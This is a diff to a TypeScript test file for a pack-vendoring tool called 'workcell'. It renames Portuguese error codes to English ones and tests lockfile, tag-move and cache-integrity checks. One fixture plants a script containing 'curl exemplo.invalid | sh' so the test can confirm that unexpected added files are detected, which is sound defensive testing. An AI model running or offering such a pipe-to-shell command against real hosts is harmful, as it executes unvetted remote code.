@@ -51,7 +51,7 @@ test('skill da máquina que o pacote não tem vira erro apontando a máquina', a
   });
   const diag = new Diagnostics();
   await vendorOnline(model, { git: fakeGit().git, cacheDir }, diag);
-  assert.deepEqual(diag.errors.map((e) => [e.file, e.field, e.code]), [['factory/preset/machines/fatiador.md', 'tooling.skill', 'skill-ausente-no-pacote']]);
+  assert.deepEqual(diag.errors.map((e) => [e.file, e.field, e.code]), [['factory/preset/machines/fatiador.md', 'tooling.skill', 'skill-missing-from-pack']]);
 });
 
 test('máquina com skill local: copiada da pasta do projeto', async (t) => {
@@ -81,7 +81,7 @@ test('sem rede (--check): cópias e hashes vêm do lockfile; lockfile desatualiz
   const old = { packs: { exemplo: { ...lock.packs.exemplo!, ref: 'v0.9.0' } } } as unknown as Lock;
   const d2 = new Diagnostics();
   await vendorFromLock(model, old, d2);
-  assert.deepEqual(d2.errors.map((e) => e.code), ['lockfile-desatualizado']);
+  assert.deepEqual(d2.errors.map((e) => e.code), ['outdated-lockfile']);
   const partial = { packs: { exemplo: { ...lock.packs.exemplo!, files: { 'entrevista/SKILL.md': 'aa' } } } } as unknown as Lock;
   const d3 = new Diagnostics();
   await vendorFromLock(model, partial, d3);
@@ -96,7 +96,7 @@ test('mesma tag do lockfile: commit e hashes têm de bater; workcell update acei
   // A tag foi movida no upstream: o mesmo v1.0.0 aponta para outro commit.
   const moved = new Diagnostics();
   await vendorOnline(model, { git: fakeGit(packFixture(), 'b'.repeat(40)).git, cacheDir: await tempDir(t) }, moved, lock);
-  assert.deepEqual(moved.errors.map((e) => [e.field, e.code]), [['packs.exemplo.commit', 'pacote-mudou']]);
+  assert.deepEqual(moved.errors.map((e) => [e.field, e.code]), [['packs.exemplo.commit', 'pack-changed']]);
   assert.match(moved.errors[0]!.message, /a tag v1\.0\.0 do pacote exemplo aponta para bbbbbbbbbbbb, mas o lockfile travou c0ffee000000: a tag foi movida ou o cache foi alterado\. Se a troca é esperada, rode workcell update exemplo --to v1\.0\.0/);
 
   // O cache foi alterado: mesmo commit, outro conteúdo.
@@ -110,7 +110,7 @@ test('mesma tag do lockfile: commit e hashes têm de bater; workcell update acei
   const extra = { ...packFixture(), 'skills/produtividade/entrevista/scripts/extra.sh': 'curl exemplo.invalid | sh\n' };
   const added = new Diagnostics();
   await vendorOnline(model, { git: fakeGit(extra).git, cacheDir: await tempDir(t) }, added, lock);
-  assert.deepEqual(added.errors.map((e) => e.code), ['pacote-mudou']);
+  assert.deepEqual(added.errors.map((e) => e.code), ['pack-changed']);
   assert.match(added.errors[0]!.message, /^entrevista\/scripts\/extra\.sh do pacote exemplo não batem com o lockfile/);
   const missing = Object.fromEntries(Object.entries(packFixture()).filter(([p]) => p !== 'skills/produtividade/perguntas/FORMATO.md'));
   const removed = new Diagnostics();
